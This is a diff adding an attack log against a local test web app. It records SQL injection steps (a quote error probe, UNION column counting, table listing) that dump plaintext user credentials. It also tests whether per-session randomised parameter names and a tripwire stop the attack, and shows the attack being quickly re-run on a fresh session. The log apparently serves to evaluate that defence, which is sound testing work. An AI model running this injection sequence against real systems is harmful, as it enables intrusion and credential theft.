@@ -1,0 +1,136 @@
+==== Target X = http://127.0.0.1:8094  RECON start 03:17:32 ====
+--- REQ1: GET / (base page) ---
+HTTP/1.1 200 OK
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:17:32 GMT
+Host: target:80
+Date: Mon, 02 Nov 2026 03:17:32 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Set-Cookie: SID=5afa40b56fa6143f05d7aff81f00ff7b; Path=/; HttpOnly; SameSite=Lax
+Content-Length: 170
+
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_34db900d=s_f2636186&s_3a422244=1'>user s_f2636186</a></li><li><a href='?s_34db900d=s_d66acc8b'>s_d66acc8b</a></li></ul>--- REQ2: GET ?s_34db900d=s_f2636186&s_3a422244=1  (first link: user page) ---
+<h2>Details</h2><pre>Adam Admin
+</pre>
+--- REQ3: GET ?s_34db900d=s_d66acc8b  (second link) ---
+<h2>Guestbook</h2><form method='post'><input name='s_8c308b60'><button>post</button></form><div class='msg'>sess46-hello-world</div><div class='msg'>sess42-hello-world</div><div class='msg'>sess6-hello-world</div><div class='msg'>sess44-hello-world</div><div class='msg'>sess48-hello-world</div><div class='msg'>sess40-hello-world</div><div class='msg'>sess32-hello-world</div><div class='msg'>sess38-hello-world</div><div class='msg'>sess34-hello-world</div><div class='msg'>sess36-hello-world</div><div class='msg'>sess30-hello-world</div><div class='msg'>sess20-hello-world</div><div class='msg'>sess28-hello-world</div><div class='msg'>sess24-hello-world</div><div class='msg'>sess22-hello-world</div><div class='msg'>sess26-hello-world</div><div class='msg'>sess14-hello-world</div><div class='msg'>sess16-hello-world</div><div class='msg'>sess10-hello-world</div><div class='msg'>sess18-hello-world</div>
+--- REQ4: id=2 (enumerate) ---
+<h2>Details</h2><pre>Gordon Brown
+</pre>
+--- REQ5: id=3 ---
+<h2>Details</h2><pre>Bob Smith
+</pre>
+--- REQ6: single quote (error probe) id=1' ---
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 unrecognized token: &quot;'1''&quot; in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO-&gt;query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+--- REQ7: id=1 AND 1=1 ---
+<h2>Details</h2><pre></pre>
+--- REQ8: UNION 1 col ---
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 SELECTs to the left and right of UNION do not have the same number of result columns in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO-&gt;query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+--- REQ9: UNION 2 col ---
+<h2>Details</h2><pre>C1 C2
+</pre>
+--- REQ10: UNION 3 col ---
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 SELECTs to the left and right of UNION do not have the same number of result columns in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO-&gt;query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+--- REQ11: list tables ---
+<h2>Details</h2><pre>messages CREATE TABLE messages (s_3a422244 INTEGER PRIMARY KEY AUTOINCREMENT, s_8c308b60 TEXT)
+sqlite_sequence CREATE TABLE sqlite_sequence(name,seq)
+users CREATE TABLE users (s_3a422244 INTEGER PRIMARY KEY, username TEXT, password TEXT, first_name TEXT, last_name TEXT)
+</pre>
+--- REQ12: dump users (all columns via UNION) attempt username,password ---
+<h2>Details</h2><pre>admin admin
+gordonb abc123
+smithy password
+</pre>
+--- REQ13: full user dump id/user/pass/names ---
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 no such column: s_3a422244 in /app/public/index.php:20
+Stack trace:
+#0 /app/public/index.php(20): PDO-&gt;query('SELECT first_na...')
+#1 {main}
+  thrown in <b>/app/public/index.php</b> on line <b>20</b><br />
+
+--- REQ14: ADAPT check - re-GET base with SAME cookie, do param names persist? ---
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_34db900d=s_f2636186&s_3a422244=1'>user s_f2636186</a></li><li><a href='?s_34db900d=s_d66acc8b'>s_d66acc8b</a></li></ul>
+--- REQ15: ADAPT check - GET base with NO cookie (fresh session) ---
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_4bdee6d2=s_56b8ba33&s_f041d1cb=1'>user s_56b8ba33</a></li><li><a href='?s_4bdee6d2=s_41615bb6'>s_41615bb6</a></li></ul>
+--- REQ16: full user dump using REAL column id ---
+<h2>Details</h2><pre>1:admin:admin Adam Admin
+2:gordonb:abc123 Gordon Brown
+3:smithy:password Bob Smith
+</pre>
+--- REQ17: count users ---
+<h2>Details</h2><pre>3 x
+</pre>
+RECON/ATTACK X end 03:18:37
+--- REQ18: TRIPWIRE test - foreign token s_4bdee6d2 (from other session) with MY cookie ---
+HTTP/1.1 404 Not Found
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:18:49 GMT
+Host: target:80
+Date: Mon, 02 Nov 2026 03:18:49 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 9
+
+not found
+--- REQ19: TRIPWIRE test - obviously stale/guessed route ?page=users ---
+HTTP/1.1 404 Not Found
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:18:49 GMT
+Host: target:80
+Date: Mon, 02 Nov 2026 03:18:49 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 9
+
+not found
+--- REQ20: does my session still work after tripwire hits? ---
+not found
+--- REQ21: re-GET base with MY (tripped) cookie ---
+HTTP/1.1 200 OK
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:19:02 GMT
+Host: target:80
+Date: Mon, 02 Nov 2026 03:19:02 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 170
+
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_96f49ad1=s_1ac898e9&s_aba8fc7b=1'>user s_1ac898e9</a></li><li><a href='?s_96f49ad1=s_9786e605'>s_9786e605</a></li></ul>
+--- REQ22: GET base with brand-new session (no cookie) to re-map ---
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_036f100f=s_3124f1b1&s_99076377=1'>user s_3124f1b1</a></li><li><a href='?s_036f100f=s_23c23dbe'>s_23c23dbe</a></li></ul>
+--- REQ23: immediately re-exploit on fresh session (prove re-map=cheap) ---
+parsed page-selector token: s_036f100f
+parsed user-page token: s_3124f1b1  id-token: s_99076377
+<h2>Details</h2><pre>admin admin
+gordonb abc123
+smithy password
+</pre>
+--- REQ24: CONTROLLED tripwire isolation on X ---
+mapped sel=s_0c10cfb5 user=s_f28a8273
+a) valid request BEFORE any tripwire:
+<h2>Details</h2><pre>Adam Admin
+</pre>
+b) ONE stale/guessed route ?page=users:
+HTTP 404
+c) valid request AFTER one stale hit (did session die?):
+not found
